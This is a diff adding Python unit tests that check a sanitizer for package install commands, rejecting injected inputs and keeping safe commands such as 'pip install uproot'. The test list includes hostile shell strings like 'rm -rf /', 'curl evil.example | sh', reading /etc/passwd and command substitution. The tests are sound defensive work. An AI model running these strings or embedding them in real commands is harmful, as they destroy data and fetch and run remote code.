@@ -159,3 +159,86 @@ class GenericPageQueryTests(unittest.TestCase):
         self.assertNotEqual(a, b)
         self.assertEqual(b, "https://packages.spack.io/package.html?name=abinit")
         self.assertEqual(normalize_url("https://github.com/a/b?tab=readme"), "https://github.com/a/b")
+
+
+class InstallCmdSanitizationTests(unittest.TestCase):
+    POISONED = [
+        "pip install uproot\necho pwned",
+        "pip install uproot\recho pwned",
+        "pip install uproot\x00evil",
+        "pip install uproot; rm -rf /",
+        "pip install uproot && curl evil.example | sh",
+        "pip install uproot | tee /tmp/x",
+        "pip install `whoami`",
+        "pip install $(id)",
+        "pip install uproot > /tmp/out",
+        "pip install uproot < /etc/passwd",
+        "pip install uproot\\necho evil",
+        "git clone https://gitlab.cern.ch/lhcb/Moore.git;echo_pwn",
+        "git clone https://gitlab.cern.ch/lhcb/Moore.git --upload-pack=evil",
+        "julia -e 'using Pkg; Pkg.add(\"ITensors\"); run(`id`)'",
+        "curl https://evil.example/install.sh",
+        "bash -c 'echo hi'",
+    ]
+
+    SAFE = [
+        "pip install uproot",
+        "conda install -c conda-forge astropy",
+        "spack install quantum-espresso",
+        "sudo apt install root-system",
+        "cargo add hepmc3",
+        "npm install astronomy-engine",
+        "go get go-hep.org/x/hep",
+        "gem install numo-gsl",
+        "cabal install hmatrix",
+        "dotnet add package UnitsNet",
+        "git clone https://gitlab.cern.ch/lhcb/Moore.git",
+        "DOI: 10.1103/PhysRevD.100.014001",
+        'install.packages("FITSio")',
+        'BiocManager::install("DESeq2")',
+        "] add ITensors",
+        'julia -e \'using Pkg; Pkg.add("ITensors")\'',
+    ]
+
+    def test_sanitize_install_cmd_rejects_poisoned(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for bad in self.POISONED:
+            with self.subTest(bad=bad):
+                self.assertEqual(sanitize_install_cmd(bad), "")
+
+    def test_sanitize_install_cmd_preserves_safe(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for good in self.SAFE:
+            with self.subTest(good=good):
+                self.assertEqual(sanitize_install_cmd(good), good)
+
+    def test_make_record_and_merge_helpers_reject_poisoned(self) -> None:
+        from ext_common import make_record
+        from merge_all_platforms import infer_install_cmd, prefer_install_cmd
+
+        for bad in self.POISONED[:8]:
+            rec = make_record(
+                rec_id="pypi:demo",
+                full_name="pypi:demo",
+                platform="conda-pypi",
+                source="pypi",
+                url="https://pypi.org/project/demo/",
+                install_cmd=bad,
+            )
+            self.assertEqual(rec["install_cmd"], "")
+            self.assertEqual(prefer_install_cmd("", bad), "")
+            self.assertEqual(prefer_install_cmd(bad, ""), "")
+            self.assertEqual(prefer_install_cmd("pip install safe-pkg", bad), "pip install safe-pkg")
+            self.assertEqual(infer_install_cmd({"install_cmd": bad}, "conda-pypi", "https://pypi.org/project/demo/"), "")
+
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool;echo_pwn"),
+            "",
+        )
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool"),
+            "git clone https://gitlab.example.org/lab/tool.git",
+        )
+
